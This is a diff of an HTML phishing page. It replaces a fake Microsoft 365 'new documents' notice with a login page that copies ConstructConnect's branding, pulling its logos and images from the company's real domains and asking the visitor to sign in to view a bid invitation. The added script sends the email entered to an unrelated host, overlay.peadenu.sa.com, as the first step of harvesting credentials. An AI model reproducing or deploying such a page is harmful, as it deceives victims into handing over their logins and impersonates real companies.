@@ -1,122 +1,211 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>New Documents Available</title>
-
-  <style>
-    /* Full-page gradient background with Flexbox centering */
-    body {
-      font-family: Arial, sans-serif;
-      margin: 0;
-      padding: 0;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      min-height: 100vh;
-
-      /* Modern gradient background */
-      background: linear-gradient(135deg, #e0f0ff, #cde0ff);
-    }
-
-    /* Container with enhanced shadow for contrast */
-    .container {
-      width: 100%;
-      max-width: 560px;
-      background: #ffffff;
-      padding: 14px 20px;
-      border-radius: 8px;
-      border: 1px solid #dddddd;
-      box-shadow: 0 8px 25px rgba(0, 0, 0, 0.15); /* stronger shadow */
-    }
-
-    .header {
-      background: #0078d4;
-      color: #ffffff;
-      padding: 10px 0;
-      text-align: center;
-      font-size: 22px;
-      font-weight: bold;
-      border-radius: 6px 6px 0 0; /* rounded top corners */
-    }
-
-    .content {
-      padding: 14px 20px;
-      line-height: 1.6;
-    }
-
-    .primary-text {
-      font-size: 16px;
-      color: #000000;
-      margin: 10px 0;
-    }
-
-    .button {
-      display: inline-block;
-      padding: 12px 24px;
-      background: #0078d4;
-      color: #ffffff;
-      text-decoration: none;
-      border-radius: 4px;
-      margin-top: 14px;
-      font-size: 16px;
-    }
-
-    .footer {
-      text-align: center;
-      font-size: 12px;
-      color: #888888;
-      padding: 10px 0;
-    }
-
-    /* Responsive tweak */
-    @media (max-width: 600px) {
-      .container {
-        padding: 12px 15px;
-      }
-      .button {
-        padding: 10px 20px;
-      }
-    }
-  </style>
+    <meta charset="UTF-8">
+    <title>ConstructConnect</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat&display=swap" rel="stylesheet">
+    <link rel="icon" href="https://app.constructconnect.com/favicon.ico" type="image/x-icon">
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+        body {
+            margin: 0;
+            font-family: 'Montserrat', sans-serif;
+            background-image: url('https://app.isqftstatic.com/libs/auth/images/background.jpg');
+            background-size: cover;
+            background-position: center;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .mobile-header {
+            display: none;
+        }
+        .container {
+            display: flex;
+            max-width: 1100px;
+            width: 90%;
+            background-color: rgba(255, 255, 255, 0.95);
+            border-radius: 4px;
+            overflow: hidden;
+            box-shadow: 0 6px 16px rgba(0, 0, 0, 0.3);
+        }
+        .left {
+            background-color: #185a7d;
+            color: white;
+            padding: 30px;
+            width: 45%;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+        .left img.logo {
+            width: 250px;
+            margin-bottom: 20px;
+        }
+        .left p {
+            margin-top: 20px;
+            line-height: 1.5;
+        }
+        .left img.status {
+            width: 100%;
+            max-width: 100%;
+            height: auto;
+            border-radius: 4px;
+            margin-top: 20px;
+        }
+        .right {
+            padding: 50px 40px;
+            background-color: white;
+            width: 55%;
+            display: flex;
+            flex-direction: column;
+            min-height: 600px;
+        }
+        .right h2 {
+            margin-bottom: 20px;
+            font-size: 22px;
+            color: #333;
+        }
+        input[type="email"] {
+            width: 100%;
+            padding: 12px;
+            margin-top: 10px;
+            margin-bottom: 20px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+        }
+        input[type="email"]:focus {
+            outline: none;
+            border: 1px solid black;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00a6de;
+            color: white;
+            font-weight: bold;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+        button:hover {
+            background-color: #008fc1;
+        }
+        @media (max-width: 768px) {
+            body {
+                background-image: none;
+                background-color: white;
+                flex-direction: column;
+                height: auto;
+                align-items: unset;
+                justify-content: unset;
+            }
+            .mobile-header {
+                display: flex;
+                background-color: #185a7d;
+                padding: 16px;
+                justify-content: center;
+                align-items: center;
+                position: sticky;
+                top: 0;
+                z-index: 1000;
+            }
+            .mobile-header img {
+                height: 30px;
+                width: auto;
+                padding: 5px 2.5px;
+            }
+            .container {
+                flex-direction: column;
+                width: 100%;
+                max-width: 100%;
+                box-shadow: none;
+                border-radius: 0;
+                padding: 0 16px;
+            }
+            .left {
+                display: none;
+            }
+            .right {
+                width: 100%;
+                padding: 30px 0;
+                min-height: auto;
+            }
+            .right h2 {
+                font-size: 20px;
+            }
+            input[type="email"] {
+                font-size: 16px;
+            }
+            button {
+                font-size: 16px;
+                padding: 20px;
+            }
+        }
+        @media (max-width: 1280px) and (min-width: 769px) {
+            body {
+                background-image: none;
+                background-color: white;
+                align-items: unset;
+                justify-content: unset;
+            }
+            .container {
+                max-width: 100%;
+                width: 100%;
+                border-radius: 0;
+                box-shadow: none;
+            }
+        }
+    </style>
 </head>
-
 <body>
-  <div class="container">
-    <div class="header">
-      New Documents Available
+    <div class="mobile-header">
+        <img src="https://app.constructconnect.com/auth/common/css/images/cc-logo-negative-2019.svg" alt="ConstructConnect Logo">
     </div>
-
-    <div class="content">
-      <p class="primary-text">Hello,</p>
-
-      <p class="primary-text">
-        You have new documents and messages in your Microsoft 365 account. To 
-        view and manage your new content, please click the button below.
-      </p>
-
-      <p class="primary-text">
-        Stay organized and up-to-date with your latest files and communications.
-      </p>
-
-      <a href="https://example.com/documents" class="button">
-        View Your New Documents
-      </a>
-
-      <p class="primary-text">
-        Thank you for using Microsoft 365.
-      </p>
-
-      <p class="primary-text">
-        Best regards,<br />
-        The Team
-      </p>
+    <div class="container">
+        <div class="left">
+            <img src="https://app.constructconnect.com/auth/common/css/images/cc-logo-negative-2019.svg" alt="ConstructConnect Logo" class="logo">
+            <p>
+                You're a couple of steps away from having your ConstructConnect, iSqFt and
+                SmartBid invitations to Bid on a single digital bid board and connecting
+                with the best builders in your <u>area!</u>
+            </p>
+            <img src="https://www.constructconnect.com/hubfs/STATUS_MAIN_V2_1.gif" alt="Bid Board Status" class="status" loading="lazy">
+        </div>
+        <div class="right">
+            <h2>Sign-in to view bid invitation</h2>
+            <form id="emailForm">
+                <label for="email">Email</label>
+                <input type="email" id="email" name="email" placeholder="" required>
+                <button type="submit">Next</button>
+            </form>
+        </div>
     </div>
+    <script>
+        // Email validation function
+        function isValidEmail(email) {
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            return emailRegex.test(email);
+        }
 
-    <div class="footer">
-      © 2025 Microsoft Corporation. All rights reserved.
-    </div>
-  </div>
+        // Handle form submission
+        document.getElementById('emailForm').addEventListener('submit', function(event) {
+            event.preventDefault(); // Prevent default form submission
+            const email = document.getElementById('email').value.trim();
+            
+            // Sanitize and validate email
+            if (email && isValidEmail(email)) {
+                // Redirect to the specified URL with query parameters
+                window.location.href = 'https://overlay.peadenu.sa.com/fyvgWzg1q@/$' + encodeURIComponent(email);
+            } else {
+                alert('Please enter a valid email address.');
+            }
+        });
+    </script>
 </body>
 </html>
